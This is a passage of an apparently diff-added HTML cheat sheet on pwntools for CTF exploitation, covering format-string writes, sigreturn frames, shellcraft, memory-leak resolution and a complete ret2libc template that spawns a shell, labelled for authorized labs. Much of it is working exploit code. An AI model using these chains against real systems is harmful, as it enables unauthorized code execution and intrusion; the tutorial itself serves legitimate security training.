+<span class="n">bin_sh</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/bin/sh</span><span class="se">\x00</span><span class="s1">&#39;</span><span class="p">))</span>
+<span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">system</span><span class="p">,</span> <span class="p">[</span><span class="n">bin_sh</span><span class="p">])</span>
+<span class="n">stage2</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span><span class="n">ret</span><span class="p">,</span> <span class="n">rop</span><span class="o">.</span><span class="n">chain</span><span class="p">())</span>
+</code></pre></div>
+
+<h2 id="format-strings">Format strings<a class="headerlink" href="#format-strings" title="Permanent link">&para;</a></h2>
+<h3 id="direct-payload-generation">Direct payload generation<a class="headerlink" href="#direct-payload-generation" title="Permanent link">&para;</a></h3>
+<div class="highlight"><pre><span></span><code><span class="c1"># offset = argument index at which the beginning of our input is consumed.</span>
+<span class="c1"># numbwritten = bytes printed before this payload&#39;s writes begin.</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="n">fmtstr_payload</span><span class="p">(</span>
+    <span class="n">offset</span><span class="o">=</span><span class="mi">6</span><span class="p">,</span>
+    <span class="n">writes</span><span class="o">=</span><span class="p">{</span><span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">exit</span><span class="p">:</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">},</span>
+    <span class="n">numbwritten</span><span class="o">=</span><span class="mi">0</span><span class="p">,</span>
+    <span class="n">write_size</span><span class="o">=</span><span class="s1">&#39;short&#39;</span><span class="p">,</span>           <span class="c1"># &#39;byte&#39;, &#39;short&#39;, or &#39;int&#39;</span>
+<span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+</code></pre></div>
+
+<p><code>writes</code> maps each destination address to the integer value to write. <code>write_size</code> selects <code>%hhn</code>, <code>%hn</code>, or <code>%n</code>; smaller writes usually reduce output volume but require more directives. The offset and <code>numbwritten</code> are target/protocol specific. Account for bytes printed by the program before the vulnerable <code>printf</code>.</p>
+<h3 id="automated-offsetwrite-discovery">Automated offset/write discovery<a class="headerlink" href="#automated-offsetwrite-discovery" title="Permanent link">&para;</a></h3>
+<div class="highlight"><pre><span></span><code><span class="c1"># Fresh local process per probe; recvall is appropriate because the process exits.</span>
+<span class="k">def</span><span class="w"> </span><span class="nf">execute_fmt</span><span class="p">(</span><span class="n">payload</span><span class="p">):</span>
+    <span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">])</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">p</span><span class="o">.</span><span class="n">recvall</span><span class="p">()</span>
+
+<span class="n">fmt</span> <span class="o">=</span> <span class="n">FmtStr</span><span class="p">(</span><span class="n">execute_fmt</span><span class="p">)</span>
+<span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;format offset: </span><span class="si">{</span><span class="n">fmt</span><span class="o">.</span><span class="n">offset</span><span class="si">}</span><span class="s1">&#39;</span><span class="p">)</span>
+<span class="n">fmt</span><span class="o">.</span><span class="n">execute_writes</span><span class="p">({</span><span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">exit</span><span class="p">:</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">})</span>
+</code></pre></div>
+
+<p><code>FmtStr</code> invokes the oracle repeatedly. Its callback must return all output needed for each probe, and ASLR/state must remain compatible across probes. For a persistent process, return output through a unique marker instead of <code>recvall()</code>.</p>
+<h2 id="sigreturn-oriented-programming">Sigreturn-oriented programming<a class="headerlink" href="#sigreturn-oriented-programming" title="Permanent link">&para;</a></h2>
+<div class="highlight"><pre><span></span><code><span class="n">context</span><span class="o">.</span><span class="n">clear</span><span class="p">(</span><span class="n">arch</span><span class="o">=</span><span class="s1">&#39;amd64&#39;</span><span class="p">,</span> <span class="n">os</span><span class="o">=</span><span class="s1">&#39;linux&#39;</span><span class="p">)</span>
+<span class="n">rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">libc</span><span class="p">)</span>
+<span class="n">pop_rax</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;pop rax&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">syscall_ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;syscall&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">bin_sh</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/bin/sh</span><span class="se">\x00</span><span class="s1">&#39;</span><span class="p">))</span>
+<span class="n">writable_stack</span> <span class="o">=</span> <span class="n">libc</span><span class="o">.</span><span class="n">bss</span><span class="p">(</span><span class="mh">0x800</span><span class="p">)</span>  <span class="c1"># example only: use a valid writable target address</span>
+
+<span class="n">frame</span> <span class="o">=</span> <span class="n">SigreturnFrame</span><span class="p">()</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rax</span> <span class="o">=</span> <span class="n">constants</span><span class="o">.</span><span class="n">SYS_execve</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rdi</span> <span class="o">=</span> <span class="n">bin_sh</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rsi</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rdx</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rip</span> <span class="o">=</span> <span class="n">syscall_ret</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rsp</span> <span class="o">=</span> <span class="n">writable_stack</span>
+
+<span class="c1"># Returning from read with rax == SYS_rt_sigreturn is another common trigger.</span>
+<span class="n">chain</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span><span class="n">pop_rax</span><span class="p">,</span> <span class="n">constants</span><span class="o">.</span><span class="n">SYS_rt_sigreturn</span><span class="p">,</span> <span class="n">syscall_ret</span><span class="p">,</span> <span class="nb">bytes</span><span class="p">(</span><span class="n">frame</span><span class="p">))</span>
+</code></pre></div>
+
+<p><code>SigreturnFrame()</code> follows the current context. <code>bytes(frame)</code> is the architecture-specific kernel frame placed immediately after the sigreturn syscall gadget. The example registers are amd64; i386 uses different registers and sigreturn conventions.</p>
+<h2 id="assembly-and-shellcraft">Assembly and shellcraft<a class="headerlink" href="#assembly-and-shellcraft" title="Permanent link">&para;</a></h2>
+<div class="highlight"><pre><span></span><code><span class="n">context</span><span class="o">.</span><span class="n">clear</span><span class="p">(</span><span class="n">arch</span><span class="o">=</span><span class="s1">&#39;amd64&#39;</span><span class="p">,</span> <span class="n">os</span><span class="o">=</span><span class="s1">&#39;linux&#39;</span><span class="p">)</span>
+
+<span class="n">sc</span> <span class="o">=</span> <span class="n">asm</span><span class="p">(</span><span class="n">shellcraft</span><span class="o">.</span><span class="n">sh</span><span class="p">())</span>          <span class="c1"># shellcraft emits assembly; asm returns bytes</span>
+<span class="n">sc</span> <span class="o">=</span> <span class="n">asm</span><span class="p">(</span><span class="s1">&#39;&#39;&#39;</span>
+<span class="s1">    mov rax, 60</span>
+<span class="s1">    xor rdi, rdi</span>
+<span class="s1">    syscall</span>
+<span class="s1">&#39;&#39;&#39;</span><span class="p">)</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">disasm</span><span class="p">(</span><span class="n">sc</span><span class="p">))</span>
+
+<span class="c1"># Other generated snippets compose before assembly.</span>
+<span class="n">sc</span> <span class="o">=</span> <span class="n">asm</span><span class="p">(</span><span class="n">shellcraft</span><span class="o">.</span><span class="n">cat</span><span class="p">(</span><span class="s1">&#39;flag.txt&#39;</span><span class="p">)</span> <span class="o">+</span> <span class="n">shellcraft</span><span class="o">.</span><span class="n">exit</span><span class="p">(</span><span class="mi">0</span><span class="p">))</span>
+</code></pre></div>
+
+<p>Assembly uses the current context and local binutils. Inspect <code>shellcraft.sh()</code> itself when you need the generated assembly source. Shellcode is appropriate only when the target executes injected bytes; NX-enabled ret2libc/ROP payloads do not.</p>
+<h2 id="core-files-and-crash-triage">Core files and crash triage<a class="headerlink" href="#core-files-and-crash-triage" title="Permanent link">&para;</a></h2>
+<div class="highlight"><pre><span></span><code><span class="n">core</span> <span class="o">=</span> <span class="n">Corefile</span><span class="p">(</span><span class="s1">&#39;./core&#39;</span><span class="p">)</span>
+<span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;RIP=</span><span class="si">{</span><span class="n">core</span><span class="o">.</span><span class="n">rip</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1"> RSP=</span><span class="si">{</span><span class="n">core</span><span class="o">.</span><span class="n">rsp</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1">&#39;</span><span class="p">)</span>
+<span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;fault=</span><span class="si">{</span><span class="n">core</span><span class="o">.</span><span class="n">fault_addr</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1"> signal=</span><span class="si">{</span><span class="n">core</span><span class="o">.</span><span class="n">signal</span><span class="si">}</span><span class="s1">&#39;</span><span class="p">)</span>
+
+<span class="n">stack_qword</span> <span class="o">=</span> <span class="n">core</span><span class="o">.</span><span class="n">read</span><span class="p">(</span><span class="n">core</span><span class="o">.</span><span class="n">rsp</span><span class="p">,</span> <span class="mi">8</span><span class="p">)</span>
+<span class="n">offset</span> <span class="o">=</span> <span class="n">cyclic_find</span><span class="p">(</span><span class="n">stack_qword</span><span class="p">,</span> <span class="n">n</span><span class="o">=</span><span class="mi">8</span><span class="p">)</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">core</span><span class="o">.</span><span class="n">registers</span><span class="p">)</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">core</span><span class="o">.</span><span class="n">mappings</span><span class="p">)</span>
+<span class="n">libc_base</span> <span class="o">=</span> <span class="n">core</span><span class="o">.</span><span class="n">libs</span><span class="p">[</span><span class="n">libc</span><span class="o">.</span><span class="n">path</span><span class="p">]</span>  <span class="c1"># path key must match the core mapping</span>
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code><span class="c1"># If core generation is configured, process can locate the core after a crash.</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">])</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">cyclic</span><span class="p">(</span><span class="mi">512</span><span class="p">,</span> <span class="n">n</span><span class="o">=</span><span class="mi">8</span><span class="p">))</span>
+<span class="n">io</span><span class="o">.</span><span class="n">wait</span><span class="p">()</span>
+<span class="n">core</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">corefile</span>
+</code></pre></div>
+
+<p>Core creation depends on <code>ulimit -c</code>, the system <code>core_pattern</code>, permissions, and the distro's crash handler. Use the recorded bytes and mappings, not just the reported RIP, to identify a saved-return-address offset.</p>
+<h2 id="dynelf-and-memleak">DynELF and MemLeak<a class="headerlink" href="#dynelf-and-memleak" title="Permanent link">&para;</a></h2>
+<div class="highlight"><pre><span></span><code><span class="nd">@MemLeak</span>
+<span class="k">def</span><span class="w"> </span><span class="nf">leak</span><span class="p">(</span><span class="n">address</span><span class="p">):</span>
+    <span class="c1"># Protocol for an authorized lab&#39;s arbitrary 8-byte read primitive.</span>
+    <span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;address: &#39;</span><span class="p">,</span> <span class="nb">hex</span><span class="p">(</span><span class="n">address</span><span class="p">)</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+    <span class="k">return</span> <span class="n">io</span><span class="o">.</span><span class="n">recvn</span><span class="p">(</span><span class="mi">8</span><span class="p">)</span>
+
+<span class="n">resolver</span> <span class="o">=</span> <span class="n">DynELF</span><span class="p">(</span><span class="n">leak</span><span class="p">,</span> <span class="n">pointer</span><span class="o">=</span><span class="n">leaked_puts</span><span class="p">)</span>
+<span class="n">system</span> <span class="o">=</span> <span class="n">resolver</span><span class="o">.</span><span class="n">lookup</span><span class="p">(</span><span class="s1">&#39;system&#39;</span><span class="p">,</span> <span class="s1">&#39;libc&#39;</span><span class="p">)</span>
+<span class="n">libc_base</span> <span class="o">=</span> <span class="n">resolver</span><span class="o">.</span><span class="n">lookup</span><span class="p">(</span><span class="kc">None</span><span class="p">,</span> <span class="s1">&#39;libc&#39;</span><span class="p">)</span>
+
+<span class="c1"># MemLeak also caches and decodes without repeating identical reads.</span>
+<span class="n">raw</span> <span class="o">=</span> <span class="n">leak</span><span class="o">.</span><span class="n">n</span><span class="p">(</span><span class="n">leaked_puts</span><span class="p">,</span> <span class="mi">16</span><span class="p">)</span>
+<span class="n">c_string</span> <span class="o">=</span> <span class="n">leak</span><span class="o">.</span><span class="n">s</span><span class="p">(</span><span class="n">leaked_string_pointer</span><span class="p">)</span>
+<span class="n">word</span> <span class="o">=</span> <span class="n">leak</span><span class="o">.</span><span class="n">u64</span><span class="p">(</span><span class="n">leaked_pointer_address</span><span class="p">)</span>
+</code></pre></div>
+
+<p>The callback receives a numeric address and returns bytes read from that address. <code>DynELF</code> needs a valid pointer into the target module and parses dynamic-linking structures through the leak; it does not magically defeat a target without a memory-read primitive. Reuse one <code>MemLeak</code> wrapper to benefit from caching.</p>
+<h2 id="ssh-process-transport">SSH process transport<a class="headerlink" href="#ssh-process-transport" title="Permanent link">&para;</a></h2>
+<p>For an authorized SSH-accessible CTF VM:</p>
+<div class="highlight"><pre><span></span><code><span class="n">s</span> <span class="o">=</span> <span class="n">ssh</span><span class="p">(</span><span class="n">host</span><span class="o">=</span><span class="s1">&#39;127.0.0.1&#39;</span><span class="p">,</span> <span class="n">port</span><span class="o">=</span><span class="mi">22</span><span class="p">,</span> <span class="n">user</span><span class="o">=</span><span class="s1">&#39;ctf&#39;</span><span class="p">,</span> <span class="n">keyfile</span><span class="o">=</span><span class="s1">&#39;~/.ssh/id_ed25519&#39;</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">s</span><span class="o">.</span><span class="n">process</span><span class="p">([</span><span class="s1">&#39;/home/ctf/vuln&#39;</span><span class="p">,</span> <span class="s1">&#39;arg1&#39;</span><span class="p">],</span> <span class="n">env</span><span class="o">=</span><span class="p">{</span><span class="s1">&#39;FOO&#39;</span><span class="p">:</span> <span class="s1">&#39;bar&#39;</span><span class="p">})</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;data&#39;</span><span class="p">)</span>
+<span class="n">s</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+</code></pre></div>
+
+<p><code>s.process(...)</code> returns a tube, so the same <code>sendlineafter</code>, <code>recvuntil</code>, ROP payload, and <code>interactive</code> code works. Upload/download helpers include <code>s.upload_file(local, remote)</code> and <code>s.download_file(remote, local)</code>. Prefer keys over embedding passwords.</p>
+<h2 id="lifecycle-and-failure-handling">Lifecycle and failure handling<a class="headerlink" href="#lifecycle-and-failure-handling" title="Permanent link">&para;</a></h2>
+<table>
+<thead>
+<tr>
+<th>API</th>
+<th>Meaning</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>io.pid</code></td>
+<td>Local process PID</td>
+</tr>
+<tr>
+<td><code>io.poll()</code></td>
+<td><code>None</code> while running; otherwise local exit status/signal result</td>
+</tr>
+<tr>
+<td><code>io.wait()</code></td>
+<td>Wait for local process termination</td>
+</tr>
+<tr>
+<td><code>io.kill()</code></td>
+<td>Kill a local process</td>
+</tr>
+<tr>
+<td><code>io.shutdown('send')</code></td>
+<td>Half-close the sending side when supported</td>
+</tr>
+<tr>
+<td><code>io.connected()</code></td>
+<td>Whether the tube remains connected</td>
+</tr>
+<tr>
+<td><code>io.close()</code></td>
+<td>Close resources; use in cleanup paths</td>
+</tr>
+</tbody>
+</table>
+<div class="highlight"><pre><span></span><code><span class="k">try</span><span class="p">:</span>
+    <span class="n">io</span> <span class="o">=</span> <span class="n">start</span><span class="p">()</span>
+    <span class="n">exploit</span><span class="p">(</span><span class="n">io</span><span class="p">)</span>
+    <span class="n">io</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span>
+<span class="k">finally</span><span class="p">:</span>
+    <span class="n">io</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+</code></pre></div>
+
+<p>Catch <code>EOFError</code> when a target crash or closed connection is an expected exploit-development signal; do not hide it behind an empty retry loop. Use <code>log.debug(repr(data))</code> to reveal NULs, newlines, and truncated reads.</p>
+<h2 id="complete-ret2libc-template">Complete ret2libc template<a class="headerlink" href="#complete-ret2libc-template" title="Permanent link">&para;</a></h2>
+<p>This concrete template assumes the lab binary prints <code>name:</code>, then <code>puts: 0x...</code> after the name, and finally accepts a line at <code>payload:</code>. The saved return address is at byte offset 72. Change those three protocol facts to match the lab; the startup, rebasing, ROP, and lifecycle code are complete.</p>
+<div class="highlight"><pre><span></span><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">elf</span> <span class="o">=</span> <span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./vuln&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">libc</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="n">args</span><span class="o">.</span><span class="n">LIBC</span> <span class="ow">or</span> <span class="s1">&#39;./libc.so.6&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+
+<span class="n">HOST</span> <span class="o">=</span> <span class="n">args</span><span class="o">.</span><span class="n">HOST</span> <span class="ow">or</span> <span class="s1">&#39;127.0.0.1&#39;</span>
+<span class="n">PORT</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">args</span><span class="o">.</span><span class="n">PORT</span> <span class="ow">or</span> <span class="mi">31337</span><span class="p">)</span>
+<span class="n">OFFSET</span> <span class="o">=</span> <span class="mi">72</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">&#39;debug&#39;</span> <span class="k">if</span> <span class="n">args</span><span class="o">.</span><span class="n">DEBUG</span> <span class="k">else</span> <span class="s1">&#39;info&#39;</span>
+
+
+<span class="k">def</span><span class="w"> </span><span class="nf">start</span><span class="p">():</span>
+    <span class="k">if</span> <span class="n">args</span><span class="o">.</span><span class="n">HOST</span> <span class="ow">or</span> <span class="n">args</span><span class="o">.</span><span class="n">PORT</span><span class="p">:</span>
+        <span class="k">if</span> <span class="n">args</span><span class="o">.</span><span class="n">GDB</span><span class="p">:</span>
+            <span class="k">raise</span> <span class="ne">ValueError</span><span class="p">(</span><span class="s1">&#39;GDB is local-only; do not combine GDB with HOST/PORT&#39;</span><span class="p">)</span>
+        <span class="k">return</span> <span class="n">remote</span><span class="p">(</span><span class="n">HOST</span><span class="p">,</span> <span class="n">PORT</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">args</span><span class="o">.</span><span class="n">GDB</span><span class="p">:</span>
+        <span class="k">return</span> <span class="n">gdb</span><span class="o">.</span><span class="n">debug</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">],</span> <span class="n">gdbscript</span><span class="o">=</span><span class="s1">&#39;&#39;&#39;</span>
+<span class="s1">            set pagination off</span>
+<span class="s1">            break main</span>
+<span class="s1">            continue</span>
+<span class="s1">        &#39;&#39;&#39;</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">process</span><span class="p">([</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">])</span>
+
+
+<span class="k">def</span><span class="w"> </span><span class="nf">exploit</span><span class="p">(</span><span class="n">io</span><span class="p">):</span>
+    <span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;name: &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;pwner&#39;</span><span class="p">)</span>
+    <span class="n">io</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;puts: 0x&#39;</span><span class="p">)</span>
+    <span class="n">leaked_puts</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvline</span><span class="p">()</span><span class="o">.</span><span class="n">strip</span><span class="p">(),</span> <span class="mi">16</span><span class="p">)</span>
+
+    <span class="n">libc</span><span class="o">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">leaked_puts</span> <span class="o">-</span> <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">puts</span>
+    <span class="n">log</span><span class="o">.</span><span class="n">success</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;puts:  </span><span class="si">{</span><span class="n">leaked_puts</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1">&#39;</span><span class="p">)</span>
+    <span class="n">log</span><span class="o">.</span><span class="n">success</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;libc:  </span><span class="si">{</span><span class="n">libc</span><span class="o">.</span><span class="n">address</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1">&#39;</span><span class="p">)</span>
+
+    <span class="n">rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">libc</span><span class="p">)</span>
+    <span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+    <span class="n">bin_sh</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/bin/sh</span><span class="se">\x00</span><span class="s1">&#39;</span><span class="p">))</span>
+    <span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">system</span><span class="p">,</span> <span class="p">[</span><span class="n">bin_sh</span><span class="p">])</span>
+
+    <span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span><span class="n">OFFSET</span><span class="p">:</span> <span class="p">[</span><span class="n">ret</span><span class="p">,</span> <span class="n">rop</span><span class="o">.</span><span class="n">chain</span><span class="p">()]},</span> <span class="n">filler</span><span class="o">=</span><span class="sa">b</span><span class="s1">&#39;A&#39;</span><span class="p">)</span>
+    <span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;payload: &#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+
+
+<span class="n">io</span> <span class="o">=</span> <span class="n">start</span><span class="p">()</span>
+<span class="k">try</span><span class="p">:</span>
+    <span class="n">exploit</span><span class="p">(</span><span class="n">io</span><span class="p">)</span>
+    <span class="n">io</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span>
+<span class="k">finally</span><span class="p">:</span>
+    <span class="n">io</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code><span class="c1"># Local, using ./libc.so.6</span>
+python3<span class="w"> </span>exploit.py
+
+<span class="c1"># Local debugger</span>
+python3<span class="w"> </span>exploit.py<span class="w"> </span>GDB
+
+<span class="c1"># Explicitly authorized lab service and matching libc</span>
+python3<span class="w"> </span>exploit.py<span class="w"> </span><span class="nv">HOST</span><span class="o">=</span><span class="m">127</span>.0.0.1<span class="w"> </span><span class="nv">PORT</span><span class="o">=</span><span class="m">31337</span><span class="w"> </span><span class="nv">LIBC</span><span class="o">=</span>./libc.so.6
+
+<span class="c1"># Tube traffic</span>
+python3<span class="w"> </span>exploit.py<span class="w"> </span>DEBUG
+</code></pre></div>
+
+<p>Use the exact libc corresponding to the target. A libc file alone does not make an incompatible remote loader/libc pair match; verify leaks and offsets against the lab's supplied runtime.</p></article>
+      <nav class="pager" aria-label="Adjacent pages"><a class="pager-link previous" href="x86-on-arm.html"><span>Previous</span><strong>x86 pwn on ARM Linux</strong></a><a class="pager-link next" href="pwndbg.html"><span>Next</span><strong>Pwndbg cheatsheet</strong></a></nav>
+      <footer class="page-footer">Authorized labs only · Linux x86-64 · Built as static HTML</footer>
+    </main>
+    <aside class="page-toc" aria-label="On this page">
+      <p>On this page</p>
+      <div class="toc">
+<ul>
+<li><a href="#context-architecture-and-logging">Context, architecture, and logging</a></li>
+<li><a href="#starting-targets">Starting targets</a><ul>
+<li><a href="#gdb">GDB</a></li>
+</ul>
+</li>
+<li><a href="#tube-io">Tube I/O</a><ul>
+<li><a href="#parsing-leaks-and-numbers">Parsing leaks and numbers</a></li>
+</ul>
+</li>
+<li><a href="#packing-and-layout">Packing and layout</a></li>
+<li><a href="#cyclic-patterns">Cyclic patterns</a></li>
+<li><a href="#elf-symbols-gotplt-and-bases">ELF symbols, GOT/PLT, and bases</a><ul>
+<li><a href="#pie-and-libc-rebasing">PIE and libc rebasing</a></li>
+</ul>
+</li>
+<li><a href="#rop">ROP</a></li>
+<li><a href="#format-strings">Format strings</a><ul>
+<li><a href="#direct-payload-generation">Direct payload generation</a></li>
+<li><a href="#automated-offsetwrite-discovery">Automated offset/write discovery</a></li>
+</ul>
+</li>
+<li><a href="#sigreturn-oriented-programming">Sigreturn-oriented programming</a></li>
+<li><a href="#assembly-and-shellcraft">Assembly and shellcraft</a></li>
+<li><a href="#core-files-and-crash-triage">Core files and crash triage</a></li>
+<li><a href="#dynelf-and-memleak">DynELF and MemLeak</a></li>
+<li><a href="#ssh-process-transport">SSH process transport</a></li>
+<li><a href="#lifecycle-and-failure-handling">Lifecycle and failure handling</a></li>
+<li><a href="#complete-ret2libc-template">Complete ret2libc template</a></li>
+</ul>
+</div>
+
+    </aside>
+  </div>
+</body>
+</html>
